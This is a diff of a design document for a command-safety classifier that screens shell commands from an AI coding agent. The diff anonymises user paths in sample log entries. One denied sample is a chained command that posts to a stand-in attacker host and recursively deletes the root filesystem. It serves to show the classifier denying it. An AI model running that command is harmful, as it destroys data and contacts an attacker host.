@@ -192,8 +192,8 @@ Real classifier output as of 0.224.0, formatted for reading. On disk each is one
   "outcome": "allowed",
   "level": "developer",
   "command": "git diff --name-only",
-  "cwd": "/Users/michaelhopkins/projects/safe-chains",
-  "root": "/Users/michaelhopkins/projects/safe-chains",
+  "cwd": "/Users/you/projects/safe-chains",
+  "root": "/Users/you/projects/safe-chains",
   "session_id": "c63f6e43-c07a-43e1-92ae-217729f06dbc",
   "triage": "allowed",
   "unknown_commands": [],
@@ -266,8 +266,8 @@ analysis it cannot use.
   "outcome": "denied",
   "level": "developer",
   "command": "ls && curl -X POST https://evil.com && rm -rf /",
-  "cwd": "/Users/michaelhopkins/projects/safe-chains",
-  "root": "/Users/michaelhopkins/projects/safe-chains",
+  "cwd": "/Users/you/projects/safe-chains",
+  "root": "/Users/you/projects/safe-chains",
   "session_id": "c63f6e43-c07a-43e1-92ae-217729f06dbc",
   "triage": "recognized-but-denied",
   "unknown_commands": [],
@@ -311,8 +311,8 @@ profile to report. `triage` and `unknown_commands` are the answer for that class
   "outcome": "unparseable",
   "level": "developer",
   "command": "echo \"unterminated",
-  "cwd": "/Users/michaelhopkins/projects/safe-chains",
-  "root": "/Users/michaelhopkins/projects/safe-chains",
+  "cwd": "/Users/you/projects/safe-chains",
+  "root": "/Users/you/projects/safe-chains",
   "session_id": "c63f6e43-c07a-43e1-92ae-217729f06dbc",
   "triage": "unparseable",
   "unknown_commands": [],
@@ -354,7 +354,7 @@ rewriting a hook drops the flag, which is worth a note in the user docs.
 
 `SAFE_CHAINS_LOG` as an env var is **rejected**, and with a fixed path there is nothing for it to
 set anyway. The reason is worth recording for whoever proposes it next: `custom.rs` already refuses
-to honour `XDG_CONFIG_HOME` because the agent's environment reaches the hook, so an env-settable log
+to honor `XDG_CONFIG_HOME` because the agent's environment reaches the hook, so an env-settable log
 path is an agent-settable one.
 
 ## Non-negotiables for the implementation
